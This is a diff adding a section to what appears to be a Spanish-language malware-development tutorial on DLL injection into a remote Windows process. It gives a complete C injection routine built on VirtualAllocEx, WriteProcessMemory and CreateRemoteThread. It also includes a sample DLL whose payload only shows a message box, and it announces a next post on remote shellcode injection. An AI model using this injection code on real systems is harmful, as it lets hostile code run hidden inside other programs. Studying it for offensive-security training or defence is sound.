@@ -151,4 +151,112 @@ _END_FUNCTION:
 
 ## 3. DLL Injection
 
-(En proceso de redacción...)
+El siguiente paso consiste en inyectar la DLL en el proceso de destino, lo que requerirá el uso de varias APIs de Windows. Aconsejo echar un vistazo a los links a la documentación oficial de las funciones.
+
+- [VirtualAllocEx](https://learn.microsoft.com/en-us/windows/win32/api/memoryapi/nf-memoryapi-virtualallocex): similar a VirtualAlloc, salvo que permite la asignación de memoria en un proceso remoto.
+
+- [WriteProcessMemory](https://learn.microsoft.com/en-us/windows/win32/api/memoryapi/nf-memoryapi-writeprocessmemory): escribe datos en el proceso remoto. En este caso, se utilizará para escribir la ruta de la DLL en el proceso de destino. 
+
+- [CreateRemoteThread](https://learn.microsoft.com/en-us/windows/win32/api/processthreadsapi/nf-processthreadsapi-createremotethread): crea un hilo en el proceso remoto
+
+Vamos con la implementación:
+
+```c
+BOOL InjectDll(IN HANDLE hProcess, IN LPWSTR szDllName) 
+{
+
+	BOOL		bResults				= FALSE;
+	LPVOID		pDllPathBuffer			= NULL;
+	DWORD		dwDllPathSize			= lstrlenW(szDllName) * sizeof(WCHAR);
+	SIZE_T		lpNumberOfBytesWritten	= 0x00;
+	HANDLE		hThread					= NULL;
+
+	pDllPathBuffer = VirtualAllocEx(hProcess, NULL, dwDllPathSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+	if (pDllPathBuffer == NULL) {
+		printf("[!] VirtualAllocEx Ha fallado con el error: %ld \n", GetLastError());
+		goto _END_FUNCTION;
+	}
+
+	printf("[i] pDllPathBuffer Asignado en: 0x%p Of Size: %d\n", pDllPathBuffer, dwDllPathSize);
+	printf("[#] Presiona <Enter> para continuar ... ");
+	getchar();
+
+	if (!WriteProcessMemory(hProcess, pDllPathBuffer, szDllName, dwDllPathSize, &lpNumberOfBytesWritten) || lpNumberOfBytesWritten != dwDllPathSize){
+		printf("[!] WriteProcessMemory Ha fallado con el error: %ld \n", GetLastError());
+		printf("[i] Se escribieron %lu de %lu Bytes\n", (DWORD)lpNumberOfBytesWritten, dwDllPathSize);
+		goto _END_FUNCTION;
+	}
+
+	printf("[i] Se han escrito satisfactoriamente %ld Bytes\n", (INT)lpNumberOfBytesWritten);
+	printf("[#] Presiona <Enter> para continuar ... ");
+	getchar();
+
+	printf("[i] Ejecutando payload ... ");
+	hThread = CreateRemoteThread(hProcess, NULL, NULL, LoadLibraryW, pDllPathBuffer, NULL, NULL);
+	if (hThread == NULL) 
+	{
+		printf("[!] CreateRemoteThread Ha fallado con el error: %ld \n", GetLastError());
+		goto _END_FUNCTION;
+	}
+
+	printf("[+] Finalizado !\n");
+	
+	bResults = TRUE;
+
+_END_FUNCTION:
+	if (hThread)
+		CloseHandle(hThread);
+	return bResults;
+}
+
+```
+
+A continuación se muestra el DLL de ejemplo inyectado:
+
+```c
+#include <Windows.h>
+#include <stdio.h>
+
+DWORD WINAPI Payload(IN LPVOID lpParameter)
+{
+    UNREFERENCED_PARAMETER(lpParameter);
+
+    MessageBoxA(NULL, "Función Payload ejecutada", "ZEROxYakuza", MB_OK | MB_ICONINFORMATION);
+
+    return 0x00;
+}
+
+
+BOOL APIENTRY DllMain (HMODULE hModule, DWORD dwReason, LPVOID lpReserved)
+{
+    UNREFERENCED_PARAMETER(lpReserved);
+
+    HANDLE	hThread = NULL;
+
+    switch (dwReason)
+    {
+        case DLL_PROCESS_ATTACH: 
+        {
+            DisableThreadLibraryCalls(hModule);
+
+            if ((hThread = CreateThread(NULL, 0x00, &Payload, NULL, 0x00, NULL)) != NULL)
+                CloseHandle(hThread);
+
+            break;
+        };
+        case DLL_THREAD_ATTACH:
+        case DLL_THREAD_DETACH:
+        case DLL_PROCESS_DETACH:
+            break;
+    }
+
+    return TRUE;
+}
+
+```
+
+---
+
+## 4. Conclusión
+
+Ya hemos llegado al final del post, así que os voy adelantando que el siguiente tratará sobre inyección remota de shellcode. ¡Manteneos atentos y seguid hackeando bien duro!
